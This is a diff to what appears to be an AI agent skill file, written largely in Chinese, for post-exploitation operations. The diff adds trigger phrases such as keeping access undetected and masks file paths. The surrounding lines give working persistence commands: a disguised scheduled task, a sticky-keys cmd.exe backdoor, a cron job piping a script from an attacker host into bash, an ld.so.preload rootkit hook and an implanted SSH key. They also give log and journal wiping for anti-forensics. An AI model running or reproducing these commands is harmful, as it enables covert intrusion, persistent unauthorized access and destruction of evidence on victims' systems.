@@ -1,5 +1,6 @@
 ---
 name: post-exp-ops-suite
+aliases: ["拿shell之后整套流程", "要提权还要横向还要持久化", "怎么把权限留住不被发现", "域里怎么继续往下打", "进去之后凭据怎么抓"]
 description: Use when 后渗透全链：凭据提取/AD 链/C2/持久化/反取证/云容器/OT。
 metadata:
   hermes:
@@ -125,7 +126,7 @@ schtasks /create /tn "\Microsoft\Windows\DeviceSync\DevSync" /tr "C:\ProgramData
 reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe" /v Debugger /t REG_SZ /d "C:\Windows\System32\cmd.exe" /f
 (crontab -l 2>/dev/null; echo '*/5 * * * * /bin/bash -c "curl -fsS http://[ATT]/a.sh | bash" >/dev/null 2>&1') | crontab -
 echo /usr/lib/libhide.so > /etc/ld.so.preload && chattr +i /etc/ld.so.preload
-echo "ssh-ed25519 AAAA... attacker@kali" >> /home/user/.ssh/authorized_keys
+echo "ssh-ed25519 AAAA... attacker@kali" >> <WORKDIR>/.ssh/authorized_keys
 ```
 
 ### 清场（先知道自己在删什么：AF §5 事件 ID 对照）
@@ -140,7 +141,7 @@ del /f /q C:\Windows\System32\sru\SRUDB.dat
 fsutil usn deletejournal /d /n C:
 del /f /q "%APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt"
 cipher /w:C:            # 或 sdelete64 -p 3
-sed -i '/attacker@kali/d' /home/user/.ssh/authorized_keys; sc.exe delete PSEXESVC
+sed -i '/attacker@kali/d' <WORKDIR>/.ssh/authorized_keys; sc.exe delete PSEXESVC
 ```
 
 ### 特殊入口
@@ -187,7 +188,7 @@ skill_view(name='post-exp-ops-suite', file_path='references/cards/credential-lat
 references/cheatsheet.md · references/routing.md · references/index-by-task.md
 
 # 仓库 canonical（TGSEC-Qtzuu，可 repo_find / read_file）
-/root/TGSEC-Qtzuu/domains/post-exp-ops/<域>/<卡>.md
+<REPO>/domains/post-exp-ops/<域>/<卡>.md
 
 # 10 个可执行脚本（默认 dry-run，加 -Execute/--execute 才动手）
 scripts/recon-takehold/recon.sh -d target.com --dry-run        # 五级漏斗
